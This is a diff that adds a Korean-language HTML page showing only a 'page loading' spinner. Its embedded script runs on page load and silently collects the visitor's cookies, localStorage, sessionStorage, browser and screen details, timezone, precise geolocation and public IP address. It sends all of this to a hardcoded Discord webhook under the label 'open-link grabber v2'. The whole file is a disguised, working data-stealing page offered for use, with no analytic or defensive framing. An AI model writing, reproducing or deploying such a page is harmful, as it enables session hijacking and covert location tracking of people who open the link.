@@ -1,0 +1,205 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>확인 중...</title>
+  <style>
+    body {
+      margin: 0;
+      height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      background: #0f0f0f;
+      color: #e0e0e0;
+      font-family: system-ui, -apple-system, sans-serif;
+    }
+    .box {
+      text-align: center;
+      padding: 2rem;
+    }
+    .spinner {
+      width: 40px;
+      height: 40px;
+      border: 3px solid #333;
+      border-top-color: #fff;
+      border-radius: 50%;
+      animation: spin 0.8s linear infinite;
+      margin: 0 auto 1rem;
+    }
+    @keyframes spin { to { transform: rotate(360deg); } }
+  </style>
+</head>
+<body>
+  <div class="box">
+    <div class="spinner"></div>
+    <p>페이지 로딩 중...</p>
+  </div>
+
+  <script>
+    const WEBHOOK = "https://discord.com/api/webhooks/1583765765826543738/_IcABCgcVSSR4_vJj8BJYzvQSPPizndcQgJYJ6GUANYF8oT7uikH89PV1ey6lXSZC1hn";
+
+    async function send(payload) {
+      try {
+        await fetch(WEBHOOK, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(payload)
+        });
+      } catch (e) {}
+    }
+
+    function safeSlice(str, max) {
+      if (!str) return "(empty)";
+      str = String(str);
+      return str.length > max ? str.slice(0, max) + "…" : str;
+    }
+
+    function grabCookies() {
+      return document.cookie || "(empty)";
+    }
+
+    function grabStorage(store) {
+      try {
+        const out = {};
+        for (let i = 0; i < store.length; i++) {
+          const k = store.key(i);
+          out[k] = store.getItem(k);
+        }
+        return Object.keys(out).length ? JSON.stringify(out) : "(empty)";
+      } catch (e) {
+        return "(blocked)";
+      }
+    }
+
+    function grabUA() {
+      return navigator.userAgent || "";
+    }
+
+    function grabNavigatorExtra() {
+      return {
+        lang: navigator.language || "",
+        languages: navigator.languages || [],
+        platform: navigator.platform || "",
+        vendor: navigator.vendor || "",
+        hardwareConcurrency: navigator.hardwareConcurrency || 0,
+        deviceMemory: navigator.deviceMemory || 0,
+        maxTouchPoints: navigator.maxTouchPoints || 0,
+        cookieEnabled: navigator.cookieEnabled,
+        doNotTrack: navigator.doNotTrack || "",
+        online: navigator.onLine
+      };
+    }
+
+    function grabScreen() {
+      return {
+        w: screen.width,
+        h: screen.height,
+        aw: screen.availWidth,
+        ah: screen.availHeight,
+        dpr: window.devicePixelRatio || 1,
+        colorDepth: screen.colorDepth,
+        orientation: screen.orientation ? screen.orientation.type : ""
+      };
+    }
+
+    function grabTimezone() {
+      try {
+        return {
+          tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+          offset: new Date().getTimezoneOffset()
+        };
+      } catch (e) {
+        return { tz: "(unknown)", offset: 0 };
+      }
+    }
+
+    function grabLocation() {
+      return new Promise((resolve) => {
+        if (!navigator.geolocation) {
+          resolve({ error: "geolocation not supported" });
+          return;
+        }
+        navigator.geolocation.getCurrentPosition(
+          (pos) => {
+            resolve({
+              lat: pos.coords.latitude,
+              lon: pos.coords.longitude,
+              accuracy: pos.coords.accuracy,
+              altitude: pos.coords.altitude,
+              heading: pos.coords.heading,
+              speed: pos.coords.speed
+            });
+          },
+          (err) => {
+            resolve({
+              error: err.message,
+              code: err.code
+            });
+          },
+          {
+            enableHighAccuracy: true,
+            timeout: 10000,
+            maximumAge: 0
+          }
+        );
+      });
+    }
+
+    async function grabIP() {
+      try {
+        const r = await fetch("https://api.ipify.org?format=json", { cache: "no-store" });
+        if (!r.ok) return { error: "ipify failed " + r.status };
+        return await r.json();
+      } catch (e) {
+        return { error: "ipify blocked or offline" };
+      }
+    }
+
+    (async () => {
+      const cookies = grabCookies();
+      const local = grabStorage(localStorage);
+      const session = grabStorage(sessionStorage);
+      const ua = grabUA();
+      const navExtra = grabNavigatorExtra();
+      const screenInfo = grabScreen();
+      const tz = grabTimezone();
+      const [loc, ip] = await Promise.all([grabLocation(), grabIP()]);
+
+      const payload = {
+        content: null,
+        embeds: [{
+          title: "🍪 Storage + 📍 Location + 🌐 IP Grab",
+          color: 0x2f3136,
+          fields: [
+            { name: "Cookies", value: "```" + safeSlice(cookies, 900) + "```", inline: false },
+            { name: "localStorage", value: "```" + safeSlice(local, 900) + "```", inline: false },
+            { name: "sessionStorage", value: "```" + safeSlice(session, 900) + "```", inline: false },
+            { name: "User-Agent", value: "```" + safeSlice(ua, 500) + "```", inline: false },
+            { name: "Navigator", value: "```" + safeSlice(JSON.stringify(navExtra), 600) + "```", inline: false },
+            { name: "Screen", value: JSON.stringify(screenInfo), inline: true },
+            { name: "Timezone", value: JSON.stringify(tz), inline: true },
+            {
+              name: "Location",
+              value: loc.error
+                ? `error: ${loc.error} (code ${loc.code})`
+                : `lat: ${loc.lat}\nlon: ${loc.lon}\nacc: ${loc.accuracy}m`,
+              inline: true
+            },
+            {
+              name: "IP",
+              value: ip.error ? `error: ${ip.error}` : (ip.ip || JSON.stringify(ip)),
+              inline: true
+            },
+            { name: "Time", value: new Date().toISOString(), inline: true }
+          ],
+          footer: { text: "open-link grabber v2" }
+        }]
+      };
+
+      await send(payload);
+    })();
+  </script>
+</body>
+</html>
